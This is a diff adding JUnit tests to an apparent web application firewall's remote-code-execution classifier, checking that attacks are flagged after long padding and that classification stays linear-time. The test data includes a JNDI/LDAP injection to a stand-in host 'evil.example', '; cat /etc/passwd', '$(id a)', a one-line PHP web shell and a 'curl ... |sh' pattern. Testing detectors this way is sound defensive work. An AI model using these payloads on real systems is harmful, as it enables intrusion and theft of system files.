@@ -122,4 +122,26 @@ class RceCoreTest {
         assertTrue(new AiwafEngine(config).evaluate(request(Map.of(), Map.of("q", "${jndi:ldap://x}"), null)).allowed());
         assertFalse(engine.evaluate(request(Map.of(), Map.of("c", "rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA=="), null)).allowed());
     }
+
+    @org.junit.jupiter.api.Test
+    void anAttackAfterALongStartIsFound() {
+        for (String padding : new String[]{"x ".repeat(8_500), "\u00e9".repeat(20_000)}) {
+            for (String attack : new String[]{"${jndi:ldap://evil.example/a}", "; cat /etc/passwd", "\\u0024{jndi:ldap://evil.example/a}", "$(id a)"}) {
+                org.junit.jupiter.api.Assertions.assertNotNull(RceCore.classify(padding + attack), attack);
+            }
+            org.junit.jupiter.api.Assertions.assertNull(RceCore.classify(padding));
+            org.junit.jupiter.api.Assertions.assertEquals("rce_php", RceCore.classifyUpload((padding + "<?php system($_GET[1]);").getBytes(java.nio.charset.StandardCharsets.UTF_8)));
+        }
+    }
+
+    @org.junit.jupiter.api.Test
+    void longTextTakesLinearTime() {
+        // Each took from 2 to 10 seconds when Java read the rest of the text again for each start.
+        for (String part : new String[]{"filename=", "filename=.php.", "$(id ", "$(sleep 1", "__${", "__class__.", "$_GET[a", "<%@ page", "java.lang.Runtime", "php://filter/"}) {
+            String text = part.repeat(65_000 / part.length());
+            org.junit.jupiter.api.Assertions.assertTimeoutPreemptively(java.time.Duration.ofSeconds(2), () -> RceCore.classify(text), part);
+        }
+        // Repeats that need more stack than there is can't be checked.
+        org.junit.jupiter.api.Assertions.assertNotNull(RceCore.classify("curl a " + "-a a ".repeat(200_000) + "|sh"));
+    }
 }
